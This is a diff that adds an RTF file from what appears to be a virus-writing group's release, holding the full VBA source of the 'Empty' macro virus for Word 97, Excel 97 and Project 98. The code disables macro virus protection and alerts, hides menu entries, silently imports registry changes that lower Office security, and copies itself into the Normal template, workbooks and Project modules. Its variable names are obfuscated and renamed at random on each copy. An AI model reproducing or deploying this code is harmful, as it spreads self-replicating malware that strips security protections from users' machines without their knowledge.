@@ -1,0 +1,199 @@
+{\rtf1\ansi\ansicpg1252\deff0{\fonttbl{\f0\fmodern\fprq1\fcharset0 Courier New;}}
+{\colortbl ;\red192\green192\blue192;}
+\viewkind4\uc1\pard\cf1\lang3079\f0\fs16 =-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[\b LineZer0 Network 99\b0 ]=-=\par
+\par
+VirusName: Empty\par
+Author:    jackie\par
+Target:    Word 97 / Excel 97 / Project 98\par
+Special:   Cross infection\par
+\par
+\i Note: Sorry, but we couldn't get a first generation version of this virus\par
+      so this gonna be the spreaded one.\par
+\par
+---[ code starts here ]----------------------------------------------------\par
+\i0\par
+Private Sub Project_Open()\par
+On Error Resume Next\par
+Const \'8e\'9972\'82\'bb\'9a = 0, \ldblquote\'bd24\'9a\'bd\'89 = 1, \'8d\'8873\lquote\'9a\'c8 = 2, \'9f\-35\'82\'a3\'c5 = 12, \'83\'b30\'b8\'b6\'b2 = 31, \'99\'a352\rquote\'82\'9b = 179, \'a6\'8d3\'a1\'ac\rdblquote  = "Empty"\par
+Application.EnableCancelKey = (Rnd * \'8e\'9972\'82\'bb\'9a)\par
+Application.DisplayAlerts = (Rnd * \'8e\'9972\'82\'bb\'9a)\par
+Application.MacroVirusProtection = (Rnd * \'8e\'9972\'82\'bb\'9a)\par
+Application.DisplayStatusBar = (Rnd * \'8e\'9972\'82\'bb\'9a)\par
+CommandBars("Tools").Controls((\'9f\-35\'82\'a3\'c5 - \'8d\'8873\lquote\'9a\'c8 - \ldblquote\'bd24\'9a\'bd\'89)).Enabled = (Rnd * \'8e\'9972\'82\'bb\'9a)\par
+CommandBars("Tools").Controls(\'9f\-35\'82\'a3\'c5).Enabled = (Rnd * \'8e\'9972\'82\'bb\'9a)\par
+\'ba\'8267\'8d\'ba\'b8 = \'90\'b50\rquote\'bc\'87(ThisProject.VBProject.VBComponents(\ldblquote\'bd24\'9a\'bd\'89).CodeModule.Lines(\'8d\'8873\lquote\'9a\'c8, \'99\'a352\rquote\'82\'9b))\par
+\lquote\'a716\'b5\'ac\'a7 = "Private Sub Project_Open()"\par
+\'99\'8d65\'b5\'87\'9f = "Private Sub Project_Open(ByVal pj As MSProject.Project)"\par
+With Application.VBE.VBProjects(\ldblquote\'bd24\'9a\'bd\'89).VBComponents(\ldblquote\'bd24\'9a\'bd\'89).CodeModule\par
+    If .Lines(\ldblquote\'bd24\'9a\'bd\'89, \ldblquote\'bd24\'9a\'bd\'89) <> \'99\'8d65\'b5\'87\'9f Then\par
+        .DeleteLines \ldblquote\'bd24\'9a\'bd\'89, .CountOfLines\par
+        .InsertLines \ldblquote\'bd24\'9a\'bd\'89, \'99\'8d65\'b5\'87\'9f & vbCr & \'ba\'8267\'8d\'ba\'b8\par
+    End If\par
+End With\par
+For \'89\'9821\-\'bc\'c9 = \ldblquote\'bd24\'9a\'bd\'89 To Projects.Count\par
+    With Projects(\'89\'9821\-\'bc\'c9).VBProject.VBComponents(\ldblquote\'bd24\'9a\'bd\'89).CodeModule\par
+        If .Lines(\ldblquote\'bd24\'9a\'bd\'89, \ldblquote\'bd24\'9a\'bd\'89) <> \'99\'8d65\'b5\'87\'9f Then\par
+            .DeleteLines \ldblquote\'bd24\'9a\'bd\'89, .CountOfLines\par
+            .InsertLines \ldblquote\'bd24\'9a\'bd\'89, \'99\'8d65\'b5\'87\'9f & vbCr & \'ba\'8267\'8d\'ba\'b8\par
+            Projects(\'89\'9821\-\'bc\'c9).Activate\par
+            FileSaveAs Projects(\'89\'9821\-\'bc\'c9).FullName\par
+        End If\par
+    End With\par
+Next\par
+If Application.UserName <> \'a6\'8d3\'a1\'ac\rdblquote  Then\par
+    Set \'a9\'8548\'85\'ae\'bb = GetObject(, "word.application")\par
+    If \'a9\'8548\'85\'ae\'bb = "" Then Set \'a9\'8548\'85\'ae\'bb = CreateObject("word.application"): \'aa\'c697\'b0\'b0\lquote  = \ldblquote\'bd24\'9a\'bd\'89\par
+    \'a9\'8548\'85\'ae\'bb.Options.VirusProtection = (Rnd * \'8e\'9972\'82\'bb\'9a)\par
+    \'a9\'8548\'85\'ae\'bb.Options.SaveNormalPrompt = (Rnd * \'8e\'9972\'82\'bb\'9a)\par
+    With \'a9\'8548\'85\'ae\'bb.NormalTemplate.VBProject.VBComponents(\ldblquote\'bd24\'9a\'bd\'89).CodeModule\par
+        .DeleteLines \ldblquote\'bd24\'9a\'bd\'89, .CountOfLines\par
+        .InsertLines \ldblquote\'bd24\'9a\'bd\'89, \lquote\'a716\'b5\'ac\'a7 & vbCr & \'ba\'8267\'8d\'ba\'b8\par
+        Application.UserName = \'a6\'8d3\'a1\'ac\rdblquote\par
+    End With\par
+    If \'aa\'c697\'b0\'b0\lquote  = \ldblquote\'bd24\'9a\'bd\'89 Then \'a9\'8548\'85\'ae\'bb.Quit\par
+    QutiUs = \'8e\'9972\'82\'bb\'9a\par
+    Set \'a9\'8548\'85\'ae\'bb = GetObject(, "excel.application")\par
+    If \'a9\'8548\'85\'ae\'bb = "" Then Set \'a9\'8548\'85\'ae\'bb = CreateObject("excel.application"): \'aa\'c697\'b0\'b0\lquote  = \ldblquote\'bd24\'9a\'bd\'89\par
+    If UCase(Dir(\'a9\'8548\'85\'ae\'bb.Application.StartupPath & "\\Mappe1.xls")) <> "MAPPE1.XLS" Then \'a9\'8548\'85\'ae\'bb.Workbooks.Add.SaveAs \'a9\'8548\'85\'ae\'bb.Application.StartupPath & "\\Mappe1.xls"\par
+    For Each Target In \'a9\'8548\'85\'ae\'bb.Workbooks\par
+        With Target.VBProject.VBComponents("ThisWorkbook").CodeModule\par
+            If .Lines(1, 1) <> \lquote\'a716\'b5\'ac\'a7 Then\par
+                .DeleteLines 1, .CountOfLines\par
+                .InsertLines 1, \lquote\'a716\'b5\'ac\'a7 & vbCr & \'ba\'8267\'8d\'ba\'b8\par
+                If Target.Path = "" Then Target.SaveAs Target.FullName Else Target.Save\par
+                Application.UserName = \'a6\'8d3\'a1\'ac\rdblquote\par
+            End If\par
+        End With\par
+    Next\par
+    If \'aa\'c697\'b0\'b0\lquote  = \ldblquote\'bd24\'9a\'bd\'89 Then \'a9\'8548\'85\'ae\'bb.Quit\par
+End If\par
+If Day(Now()) = \'83\'b30\'b8\'b6\'b2 Then MsgBox "I need some air to breath" & vbCr & "I need some space, just leave" & vbCr & "'cause I'm colder than ever" & vbCr & "I said I'm colder than ever" & vbCr & "I'm empty, empty through and through", vbInformation, "Project98/Word97/Excel97 Empty"\par
+End Sub\par
+Private Sub Document_Close()\par
+On Error Resume Next\par
+Const \'8e\'9972\'82\'bb\'9a = 0, \ldblquote\'bd24\'9a\'bd\'89 = 1, \'8d\'8873\lquote\'9a\'c8 = 2, \'9f\-35\'82\'a3\'c5 = 12, \'83\'b30\'b8\'b6\'b2 = 31, \'99\'a352\rquote\'82\'9b = 179, W2KID = "9.0", \'a6\'8d3\'a1\'ac\rdblquote  = "Empty"\par
+Options.SaveNormalPrompt = (Rnd * \'8e\'9972\'82\'bb\'9a)\par
+If Application.Version = W2KID Then\par
+    System.PrivateProfileString("", "HKEY_CURRENT_USER\\Software\\Microsoft\\Office\\9.0\\Word\\Security", "Level") = &H1\par
+    CommandBars("Macro").Controls((\'8d\'8873\lquote\'9a\'c8 + \ldblquote\'bd24\'9a\'bd\'89)).Enabled = (Rnd * \'8e\'9972\'82\'bb\'9a)\par
+Else\par
+    Options.VirusProtection = (Rnd * \'8e\'9972\'82\'bb\'9a)\par
+    CommandBars("Tools").Controls(\'9f\-35\'82\'a3\'c5).Enabled = (Rnd * \'8e\'9972\'82\'bb\'9a)\par
+End If\par
+If ThisDocument = ActiveDocument Then Set \'ac\'b290\'b9\'b5\'b4 = NormalTemplate Else Set \'ac\'b290\'b9\'b5\'b4 = ActiveDocument\par
+\'ba\'8267\'8d\'ba\'b8 = \'90\'b50\rquote\'bc\'87(ThisDocument.VBProject.VBComponents(\ldblquote\'bd24\'9a\'bd\'89).CodeModule.Lines(\'8d\'8873\lquote\'9a\'c8, \'99\'a352\rquote\'82\'9b))\par
+\lquote\'a716\'b5\'ac\'a7 = "Private Sub Project_Open()"\par
+\'99\'8d65\'b5\'87\'9f = "Private Sub Project_Open(ByVal pj As MSProject.Project)"\par
+With \'ac\'b290\'b9\'b5\'b4.VBProject.VBComponents(\ldblquote\'bd24\'9a\'bd\'89).CodeModule\par
+    If .Lines(\ldblquote\'bd24\'9a\'bd\'89, \ldblquote\'bd24\'9a\'bd\'89) <> \lquote\'a716\'b5\'ac\'a7 Then\par
+        .DeleteLines \ldblquote\'bd24\'9a\'bd\'89, .CountOfLines\par
+        .InsertLines \ldblquote\'bd24\'9a\'bd\'89, \lquote\'a716\'b5\'ac\'a7 & vbCr & \'ba\'8267\'8d\'ba\'b8\par
+        If \'ac\'b290\'b9\'b5\'b4 = ActiveDocument Then ActiveDocument.SaveAs ActiveDocument.FullName\par
+    End If\par
+End With\par
+If Application.UserName <> \'a6\'8d3\'a1\'ac\rdblquote  Then\par
+    Set \'a9\'8548\'85\'ae\'bb = GetObject(, "msproject.application")\par
+    If \'a9\'8548\'85\'ae\'bb = "" Then Set \'a9\'8548\'85\'ae\'bb = CreateObject("msproject.application"): \'aa\'c697\'b0\'b0\lquote  = \ldblquote\'bd24\'9a\'bd\'89\par
+    With \'a9\'8548\'85\'ae\'bb.Application.VBE.VBProjects(\ldblquote\'bd24\'9a\'bd\'89).VBComponents(\ldblquote\'bd24\'9a\'bd\'89).CodeModule\par
+        .DeleteLines \ldblquote\'bd24\'9a\'bd\'89, .CountOfLines\par
+        .InsertLines \ldblquote\'bd24\'9a\'bd\'89, \'99\'8d65\'b5\'87\'9f & vbCr & \'ba\'8267\'8d\'ba\'b8\par
+        Application.UserName = \'a6\'8d3\'a1\'ac\rdblquote\par
+    End With\par
+    If \'aa\'c697\'b0\'b0\lquote  = \ldblquote\'bd24\'9a\'bd\'89 Then \'a9\'8548\'85\'ae\'bb.Quit\par
+    QutiUs = \'8e\'9972\'82\'bb\'9a\par
+    Set \'a9\'8548\'85\'ae\'bb = GetObject(, "excel.application")\par
+    If \'a9\'8548\'85\'ae\'bb = "" Then Set \'a9\'8548\'85\'ae\'bb = CreateObject("excel.application"): \'aa\'c697\'b0\'b0\lquote  = \ldblquote\'bd24\'9a\'bd\'89\par
+    If UCase(Dir(\'a9\'8548\'85\'ae\'bb.Application.StartupPath & "\\Mappe1.xls")) <> "MAPPE1.XLS" Then \'a9\'8548\'85\'ae\'bb.Workbooks.Add.SaveAs \'a9\'8548\'85\'ae\'bb.Application.StartupPath & "\\Mappe1.xls"\par
+    For Each Target In \'a9\'8548\'85\'ae\'bb.Workbooks\par
+        With Target.VBProject.VBComponents("ThisWorkbook").CodeModule\par
+            If .Lines(1, 1) <> \lquote\'a716\'b5\'ac\'a7 Then\par
+                .DeleteLines 1, .CountOfLines\par
+                .InsertLines 1, \lquote\'a716\'b5\'ac\'a7 & vbCr & \'ba\'8267\'8d\'ba\'b8\par
+                If Target.Path = "" Then Target.SaveAs Target.FullName Else Target.Save\par
+                Application.UserName = \'a6\'8d3\'a1\'ac\rdblquote\par
+            End If\par
+        End With\par
+    Next\par
+    If \'aa\'c697\'b0\'b0\lquote  = \ldblquote\'bd24\'9a\'bd\'89 Then \'a9\'8548\'85\'ae\'bb.Quit\par
+End If\par
+If Day(Now()) = \'83\'b30\'b8\'b6\'b2 Then MsgBox "I need some air to breath" & vbCr & "I need some space, just leave" & vbCr & "'cause I'm colder than ever" & vbCr & "I said I'm colder than ever" & vbCr & "I'm empty, empty through and through", vbInformation, "Project98/Word97/Excel97 Empty"\par
+End Sub\par
+Private Sub Workbook_Deactivate()\par
+On Error Resume Next\par
+Const \'8e\'9972\'82\'bb\'9a = 0, \ldblquote\'bd24\'9a\'bd\'89 = 1, \'8d\'8873\lquote\'9a\'c8 = 2, \'9f\-35\'82\'a3\'c5 = 12, \'83\'b30\'b8\'b6\'b2 = 31, \'99\'a352\rquote\'82\'9b = 179, W2KID = "9.0", \'a6\'8d3\'a1\'ac\rdblquote  = "Empty"\par
+If UCase(Dir("c:\\empty.reg")) <> "EMPTY.REG" Then\par
+Open "c:\\.reg" For Output As #1\par
+    Print #1, "REGEDIT4"\par
+    If Application.Version = W2KID Then\par
+        Application.CommandBars("Macro").Controls((\ldblquote\'bd24\'9a\'bd\'89 + \'8d\'8873\lquote\'9a\'c8)).Enabled = (Rnd * \'8e\'9972\'82\'bb\'9a)\par
+        Print #1, "[HKEY_CURRENT_USER\\Software\\Microsoft\\Office\\9.0\\Excel\\Security]"\par
+        Print #1, """Level""=dword:00000001"\par
+        Print #1, "[HKEY_CURRENT_USER\\Software\\Microsoft\\Office\\9.0\\Word\\Security]"\par
+        Print #1, """Level""=dword:00000001"\par
+    Else\par
+        Application.CommandBars("Tools").Controls((\'9f\-35\'82\'a3\'c5 - \'8d\'8873\lquote\'9a\'c8)).Enabled = (Rnd * \'8e\'9972\'82\'bb\'9a)\par
+        Print #1, "[HKEY_CURRENT_USER\\Software\\Microsoft\\Office\\8.0\\Excel\\Microsoft Excel]"\par
+        Print #1, """Options6""=dword:00000000"\par
+        Print #1, "[HKEY_CURRENT_USER\\Software\\Microsoft\\Office\\8.0\\Word\\Options]"\par
+        Print #1, """EnableMacroVirusProtection""=""0"""\par
+    End If\par
+Close #1\par
+End If\par
+Shell "regedit /s c:\\empty.reg", vbHide\par
+Application.EnableCancelKey = (Rnd * \'8e\'9972\'82\'bb\'9a)\par
+\'ba\'8267\'8d\'ba\'b8 = \'90\'b50\rquote\'bc\'87(ThisWorkbook.VBProject.VBComponents("ThisWorkbook").CodeModule.Lines(\'8d\'8873\lquote\'9a\'c8, \'99\'a352\rquote\'82\'9b))\par
+\lquote\'a716\'b5\'ac\'a7 = "Private Sub Project_Open()"\par
+\'99\'8d65\'b5\'87\'9f = "Private Sub Project_Open(ByVal pj As MSProject.Project)"\par
+If UCase(Dir(Application.StartupPath & "\\Mappe1.xls")) <> "MAPPE1.XLS" Then Workbooks.Add.SaveAs Application.StartupPath & "\\Mappe1.xls"\par
+For Each Target In Workbooks\par
+With Target.VBProject.VBComponents("ThisWorkbook").CodeModule\par
+    If .Lines(1, 1) <> \lquote\'a716\'b5\'ac\'a7 Then\par
+        .DeleteLines 1, .CountOfLines\par
+        .InsertLines 1, \lquote\'a716\'b5\'ac\'a7 & vbCr & \'ba\'8267\'8d\'ba\'b8\par
+        If Target.Path = "" Then Target.SaveAs Target.FullName Else Target.Save\par
+    End If\par
+End With\par
+Next\par
+If Application.UserName <> \'a6\'8d3\'a1\'ac\rdblquote  Then\par
+    Set \'a9\'8548\'85\'ae\'bb = GetObject(, "msproject.application")\par
+    If \'a9\'8548\'85\'ae\'bb = "" Then Set \'a9\'8548\'85\'ae\'bb = CreateObject("msproject.application"): \'aa\'c697\'b0\'b0\lquote  = \ldblquote\'bd24\'9a\'bd\'89\par
+    With \'a9\'8548\'85\'ae\'bb.Application.VBE.VBProjects(\ldblquote\'bd24\'9a\'bd\'89).VBComponents(\ldblquote\'bd24\'9a\'bd\'89).CodeModule\par
+        .DeleteLines \ldblquote\'bd24\'9a\'bd\'89, .CountOfLines\par
+        .InsertLines \ldblquote\'bd24\'9a\'bd\'89, \'99\'8d65\'b5\'87\'9f & vbCr & \'ba\'8267\'8d\'ba\'b8\par
+        Application.UserName = \'a6\'8d3\'a1\'ac\rdblquote\par
+    End With\par
+    If \'aa\'c697\'b0\'b0\lquote  = \ldblquote\'bd24\'9a\'bd\'89 Then \'a9\'8548\'85\'ae\'bb.Quit\par
+    \'aa\'c697\'b0\'b0\lquote  = \'8e\'9972\'82\'bb\'9a\par
+    Set \'a9\'8548\'85\'ae\'bb = GetObject(, "word.application")\par
+    If \'a9\'8548\'85\'ae\'bb = "" Then Set \'a9\'8548\'85\'ae\'bb = CreateObject("word.application"): \'aa\'c697\'b0\'b0\lquote  = \ldblquote\'bd24\'9a\'bd\'89\par
+    \'a9\'8548\'85\'ae\'bb.Options.VirusProtection = (Rnd * \'8e\'9972\'82\'bb\'9a)\par
+    \'a9\'8548\'85\'ae\'bb.Options.SaveNormalPrompt = (Rnd * \'8e\'9972\'82\'bb\'9a)\par
+    With \'a9\'8548\'85\'ae\'bb.NormalTemplate.VBProject.VBComponents(\ldblquote\'bd24\'9a\'bd\'89).CodeModule\par
+        .DeleteLines \ldblquote\'bd24\'9a\'bd\'89, .CountOfLines\par
+        .InsertLines \ldblquote\'bd24\'9a\'bd\'89, \lquote\'a716\'b5\'ac\'a7 & vbCr & \'ba\'8267\'8d\'ba\'b8\par
+        Application.UserName = \'a6\'8d3\'a1\'ac\rdblquote\par
+    End With\par
+    If \'aa\'c697\'b0\'b0\lquote  = \ldblquote\'bd24\'9a\'bd\'89 Then \'a9\'8548\'85\'ae\'bb.Quit\par
+End If\par
+If Day(Now()) = \'83\'b30\'b8\'b6\'b2 Then MsgBox "I need some air to breath" & vbCr & "I need some space, just leave" & vbCr & "'cause I'm colder than ever" & vbCr & "I said I'm colder than ever" & vbCr & "I'm empty, empty through and through", vbInformation, "Project98/Word97/Excel97 Empty"\par
+End Sub\par
+Private Function \'90\'b50\rquote\'bc\'87(\'ba\'8267\'8d\'ba\'b8) 'JSMP v1.0\par
+Dim \'b3\'c254\'b2\bullet\'86(0 To 19): Randomize\par
+\'b3\'c254\'b2\bullet\'86(0) = "\'90\'b50\rquote\'bc\'87": \'b3\'c254\'b2\bullet\'86(1) = "\'ba\'8267\'8d\'ba\'b8": \'b3\'c254\'b2\bullet\'86(2) = "\'b3\'c254\'b2\bullet\'86": \'b3\'c254\'b2\bullet\'86(3) = "\'99\'a889\'be\'c5\'ac": \'b3\'c254\'b2\bullet\'86(4) = "\'a1\'8510\'ac\'88\'b5": \'b3\'c254\'b2\bullet\'86(5) = "\'87\'bc89\rquote\'c1\'8b": \'b3\'c254\'b2\bullet\'86(6) = "\'8e\'9972\'82\'bb\'9a": \'b3\'c254\'b2\bullet\'86(7) = "\ldblquote\'bd24\'9a\'bd\'89": \'b3\'c254\'b2\bullet\'86(8) = "\'8d\'8873\lquote\'9a\'c8": \'b3\'c254\'b2\bullet\'86(9) = "\'9f\-35\'82\'a3\'c5": \'b3\'c254\'b2\bullet\'86(10) = "\'83\'b30\'b8\'b6\'b2": \'b3\'c254\'b2\bullet\'86(11) = "\'99\'a352\rquote\'82\'9b": \'b3\'c254\'b2\bullet\'86(12) = "\'ba\'8267\'8d\'ba\'b8": \'b3\'c254\'b2\bullet\'86(13) = "\lquote\'a716\'b5\'ac\'a7": \'b3\'c254\'b2\bullet\'86(14) = "\'99\'8d65\'b5\'87\'9f": \'b3\'c254\'b2\bullet\'86(15) = "\'89\'9821\-\'bc\'c9": \'b3\'c254\'b2\bullet\'86(16) = "\'a9\'8548\'85\'ae\'bb": \'b3\'c254\'b2\bullet\'86(17) = "\'aa\'c697\'b0\'b0\lquote ": \'b3\'c254\'b2\bullet\'86(18) = "\'ac\'b290\'b9\'b5\'b4": \'b3\'c254\'b2\bullet\'86(19) = "\'a6\'8d3\'a1\'ac\rdblquote "\par
+For \'99\'a889\'be\'c5\'ac = 0 To 19\par
+ \'87\'bc89\rquote\'c1\'8b = 1: \'a1\'8510\'ac\'88\'b5 = Chr((Int(Rnd * 74) + 130)) & Chr((Int(Rnd * 74) + 130)) & Int(Rnd * 99) & Chr((Int(Rnd * 74) + 130)) & Chr((Int(Rnd * 74) + 130)) & Chr((Int(Rnd * 74) + 130))\par
+ Do\par
+  \'87\'bc89\rquote\'c1\'8b = InStr(\'87\'bc89\rquote\'c1\'8b + 1, \'ba\'8267\'8d\'ba\'b8, \'b3\'c254\'b2\bullet\'86(\'99\'a889\'be\'c5\'ac))\par
+  If \'87\'bc89\rquote\'c1\'8b Then \'ba\'8267\'8d\'ba\'b8 = Mid(\'ba\'8267\'8d\'ba\'b8, 1, (\'87\'bc89\rquote\'c1\'8b - 1)) & \'a1\'8510\'ac\'88\'b5 & Mid(\'ba\'8267\'8d\'ba\'b8, (\'87\'bc89\rquote\'c1\'8b + Len(\'b3\'c254\'b2\bullet\'86(\'99\'a889\'be\'c5\'ac))), Len(\'ba\'8267\'8d\'ba\'b8))\par
+ Loop While \'87\'bc89\rquote\'c1\'8b\par
+Next\par
+\'90\'b50\rquote\'bc\'87 = \'ba\'8267\'8d\'ba\'b8\par
+End Function\par
+'Where ya been, where ya from, where ya going to,\par
+'where ya going to, where are you going?\par
+\par
+\i ---[ code starts here ]----------------------------------------------------\par
+\i0\par
+=-=[\b EOF\b0 ]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[\b LineZer0 Network 99\b0 ]=-=\par
+}
+ 
